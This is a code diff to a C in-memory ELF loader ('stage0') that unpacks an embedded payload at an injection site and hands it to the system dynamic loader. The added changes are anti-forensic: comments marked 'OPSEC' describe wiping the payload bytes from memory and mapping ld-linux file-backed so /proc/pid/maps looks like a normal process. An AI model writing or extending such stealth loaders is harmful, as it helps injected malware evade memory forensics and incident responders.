@@ -58,8 +58,10 @@
 #define PROT_READ  0x1
 #define PROT_WRITE 0x2
 #define PROT_EXEC  0x4
+#define PROT_NONE  0x0
 
 #define MAP_PRIVATE   0x02
+#define MAP_FIXED     0x10
 #define MAP_ANONYMOUS 0x20
 #define MAP_GROWSDOWN 0x0100
 
@@ -382,7 +384,19 @@ static inline void jump_with_stack(uintptr_t dest, uintptr_t *new_stack) {
 }
 
 static inline void clear_cache(void *start, void *end) {
-  __builtin___clear_cache((char *)start, (char *)end);
+  // Flush both I-cache and D-cache for the range, like compiler-rt's
+  // __clear_cache, but without pulling in compiler-rt (nostdlib build).
+  uintptr_t lo = (uintptr_t)start & ~7ull;
+  uintptr_t hi = (uintptr_t)end;
+  for (uintptr_t p = lo; p < hi; p += 64) {
+    __asm__ volatile("dc cvau, %0" ::"r"(p) : "memory");
+  }
+  __asm__ volatile("dsb ish" ::: "memory");
+  for (uintptr_t p = lo; p < hi; p += 64) {
+    __asm__ volatile("ic ivau, %0" ::"r"(p) : "memory");
+  }
+  __asm__ volatile("dsb ish\n"
+                   "isb\n" ::: "memory");
 }
 
 #else
@@ -899,7 +913,129 @@ static int map_elf(const uint8_t *data, uint64_t data_len, struct mapped_elf *ou
   return 1;
 }
 
-static int mmap_file_ro(const char *path, uint8_t **data, uint64_t *data_len) {
+static int map_elf_file_backed(int fd, const uint8_t *hdr, uint64_t data_len, struct mapped_elf *out) {
+  const Elf_Ehdr *eh = (const Elf_Ehdr *)hdr;
+  if (eh->e_phoff == 0 || eh->e_phentsize != sizeof(Elf_Phdr) || eh->e_phnum == 0) {
+    return 0;
+  }
+  if ((uint64_t)eh->e_phoff + (uint64_t)eh->e_phnum * sizeof(Elf_Phdr) > data_len) {
+    return 0;
+  }
+
+  const Elf_Phdr *ph = (const Elf_Phdr *)(hdr + (size_t)eh->e_phoff);
+  uint64_t min_vaddr = UINT64_MAX;
+  uint64_t max_vaddr_end = 0;
+  const Elf_Phdr *ph_off0 = NULL;
+
+  for (uint16_t i = 0; i < eh->e_phnum; i++) {
+    if (ph[i].p_type != PT_LOAD) {
+      continue;
+    }
+    if (ph[i].p_offset == 0) {
+      ph_off0 = &ph[i];
+    }
+    if (ph[i].p_vaddr < min_vaddr) {
+      min_vaddr = ph[i].p_vaddr;
+    }
+    uint64_t end = (uint64_t)ph[i].p_vaddr + (uint64_t)ph[i].p_memsz;
+    if (end > max_vaddr_end) {
+      max_vaddr_end = end;
+    }
+  }
+  if (min_vaddr == UINT64_MAX || max_vaddr_end == 0 || !ph_off0) {
+    return 0;
+  }
+
+  uint64_t map_lo = page_floor(min_vaddr);
+  uint64_t map_hi = page_ceil(max_vaddr_end);
+  uint64_t map_sz = map_hi - map_lo;
+  if (map_hi > (uint64_t)UINTPTR_MAX || map_sz > (uint64_t)SIZE_MAX) {
+    return 0;
+  }
+
+  // Reserve the address range with a whole-file PROT_NONE mapping, the way
+  // the kernel does for ET_DYN images. Segment mappings then replace parts
+  // of it with MAP_FIXED; the gaps stay file-backed and PROT_NONE, exactly
+  // like a normally-executed interpreter. /proc/pid/maps shows the ld-linux
+  // path instead of anonymous memory.
+  uint8_t *mapping = (uint8_t *)sys_mmap(NULL, (size_t)map_sz, PROT_NONE, MAP_PRIVATE, fd, 0);
+  if (is_syscall_err_ptr(mapping)) {
+    return 0;
+  }
+
+  uint8_t *base = mapping - (uintptr_t)map_lo;
+
+  for (uint16_t i = 0; i < eh->e_phnum; i++) {
+    if (ph[i].p_type != PT_LOAD) {
+      continue;
+    }
+    if ((uint64_t)ph[i].p_offset + (uint64_t)ph[i].p_filesz > data_len) {
+      return 0;
+    }
+
+    int prot = 0;
+    if (ph[i].p_flags & PF_R) prot |= PROT_READ;
+    if (ph[i].p_flags & PF_W) prot |= PROT_WRITE;
+    if (ph[i].p_flags & PF_X) prot |= PROT_EXEC;
+
+    uint64_t seg_page = page_floor((uint64_t)ph[i].p_vaddr);
+    // p_vaddr is congruent to p_offset modulo the page size, so this file
+    // offset is page-aligned.
+    uint64_t off_page = (uint64_t)ph[i].p_offset - ((uint64_t)ph[i].p_vaddr - seg_page);
+
+    // Map the file-backed portion covering p_filesz (rounded up to a page
+    // boundary), replacing the reservation.
+    uint64_t file_end = (uint64_t)ph[i].p_vaddr + (uint64_t)ph[i].p_filesz;
+    uint64_t file_map_end = page_ceil(file_end);
+    uint64_t file_map_len = file_map_end - seg_page;
+    if (file_map_len) {
+      void *seg = sys_mmap(base + (uintptr_t)seg_page, (size_t)file_map_len, prot, MAP_PRIVATE | MAP_FIXED, fd, off_page);
+      if (is_syscall_err_ptr(seg)) {
+        return 0;
+      }
+    }
+
+    // Flush caches only over the mapped segment pages: the PROT_NONE gap
+    // pages between segments fault on dc cvau on some cores/hypervisors.
+#if defined(__aarch64__)
+    clear_cache(base + (uintptr_t)seg_page, base + (uintptr_t)file_map_end);
+#endif
+    if ((uint64_t)ph[i].p_memsz > (uint64_t)ph[i].p_filesz) {
+      // Zero the tail of the partial page after p_filesz, like the kernel's
+      // padzero(). The mapping is private, so this is a COW write.
+      if (file_end != file_map_end && file_map_len) {
+        uint8_t *bss = base + (uintptr_t)file_end;
+        uint64_t bss_len = file_map_end - file_end;
+        if (sys_mprotect(base + (uintptr_t)seg_page, (size_t)file_map_len, prot | PROT_WRITE) != 0) {
+          return 0;
+        }
+        memset8(bss, 0, (size_t)bss_len);
+        if (sys_mprotect(base + (uintptr_t)seg_page, (size_t)file_map_len, prot) != 0) {
+          return 0;
+        }
+      }
+      // Anonymous zero pages for the rest of the BSS, like set_brk().
+      uint64_t mem_end = page_ceil((uint64_t)ph[i].p_vaddr + (uint64_t)ph[i].p_memsz);
+      if (mem_end > file_map_end) {
+        void *bss = sys_mmap(base + (uintptr_t)file_map_end, (size_t)(mem_end - file_map_end), prot,
+                            MAP_PRIVATE | MAP_ANONYMOUS | MAP_FIXED, -1, 0);
+        if (is_syscall_err_ptr(bss)) {
+          return 0;
+        }
+      }
+    }
+  }
+
+  out->base = base;
+  out->machine = eh->e_machine;
+  out->phentsize = eh->e_phentsize;
+  out->phnum = eh->e_phnum;
+  out->phdr = (uintptr_t)(base + (uintptr_t)ph_off0->p_vaddr + (uintptr_t)eh->e_phoff);
+  out->entry = (uintptr_t)(base + (uintptr_t)eh->e_entry);
+  return 1;
+}
+
+static int mmap_file_ro_fd(const char *path, int *fd_out, uint8_t **data, uint64_t *data_len) {
   long fd = sys_openat(AT_FDCWD, path, O_RDONLY, 0);
   if (fd < 0) {
     return 0;
@@ -913,12 +1049,12 @@ static int mmap_file_ro(const char *path, uint8_t **data, uint64_t *data_len) {
   (void)sys_lseek((int)fd, 0, SEEK_SET);
 
   uint8_t *mapping = (uint8_t *)sys_mmap(NULL, (size_t)sz, PROT_READ, MAP_PRIVATE, (int)fd, 0);
-  (void)sys_close((int)fd);
-
   if (is_syscall_err_ptr(mapping)) {
+    (void)sys_close((int)fd);
     return 0;
   }
 
+  *fd_out = (int)fd;
   *data = mapping;
   *data_len = (uint64_t)sz;
   return 1;
@@ -1055,6 +1191,10 @@ __attribute__((section(".text._start"), noreturn)) void _start(void) {
 
   const uint8_t *payload = (const uint8_t *)(&g_msda + 1);
   uint64_t payload_len = g_msda.payload_len;
+  // Capture the embedded blob range before anything reassigns payload/payload_len,
+  // so the wipe below always covers the resident copy regardless of compression.
+  volatile uint8_t *wipe_start = (volatile uint8_t *)&g_msda;
+  uint64_t wipe_len = sizeof(g_msda) + payload_len;
   uint8_t *depacked = NULL;
   uint64_t depacked_len = 0;
 
@@ -1083,26 +1223,53 @@ __attribute__((section(".text._start"), noreturn)) void _start(void) {
     (void)sys_munmap(depacked, (size_t)depacked_len);
   }
 
+  // OPSEC: wipe the resident blob (MSDA header + embedded payload, compressed
+  // or not) so no \x7fELF or aPLib bytes remain at the injection site. Only
+  // stage0's own .text and strings stay live; the wipe starts at g_msda,
+  // which the linker script places last. The runner maps the blob R+X, so
+  // make the tail pages writable first, then restore.
+  {
+    uintptr_t wipe_lo = page_floor((uintptr_t)wipe_start);
+    uintptr_t wipe_end = (uintptr_t)wipe_start + (uintptr_t)wipe_len;
+    size_t prot_len = (size_t)(wipe_end - wipe_lo);
+    if (sys_mprotect((void *)wipe_lo, prot_len, PROT_READ | PROT_WRITE) == 0) {
+      memset8((void *)wipe_start, 0, (size_t)wipe_len);
+      (void)sys_mprotect((void *)wipe_lo, prot_len, PROT_READ | PROT_EXEC);
+    }
+  }
+
   DBG("stage0: exe mapped\n");
 
   // Map the system dynamic loader into memory.
   uint8_t *ld_file = NULL;
   uint64_t ld_file_len = 0;
-  if (!mmap_file_ro(path_ld_linux, &ld_file, &ld_file_len)) {
-    if (!mmap_file_ro(path_ld_linux_alt, &ld_file, &ld_file_len)) {
-      sys_exit_group(125);
-    }
+  long fd_ld = -1;
+  int have_ld = 0;
+  if (mmap_file_ro_fd(path_ld_linux, (int *)&fd_ld, &ld_file, &ld_file_len)) {
+    have_ld = 1;
+  } else if (mmap_file_ro_fd(path_ld_linux_alt, (int *)&fd_ld, &ld_file, &ld_file_len)) {
+    have_ld = 1;
+  }
+  if (!have_ld) {
+    sys_exit_group(125);
   }
 
   if (!is_compatible_elf(ld_file, exe.machine)) {
+    (void)sys_munmap(ld_file, (size_t)ld_file_len);
+    (void)sys_close((int)fd_ld);
     sys_exit_group(126);
   }
 
   struct mapped_elf interp = {0};
-  if (!map_elf(ld_file, ld_file_len, &interp)) {
+  if (!map_elf_file_backed((int)fd_ld, ld_file, ld_file_len, &interp)) {
+    (void)sys_munmap(ld_file, (size_t)ld_file_len);
+    (void)sys_close((int)fd_ld);
     sys_exit_group(127);
   }
   (void)sys_munmap(ld_file, (size_t)ld_file_len);
+  (void)sys_close((int)fd_ld);
+  // OPSEC: the interpreter is now mapped file-backed from its ld-linux path,
+  // so /proc/pid/maps looks like a normally-executed interpreter.
 
   DBG("stage0: ld mapped\n");
 
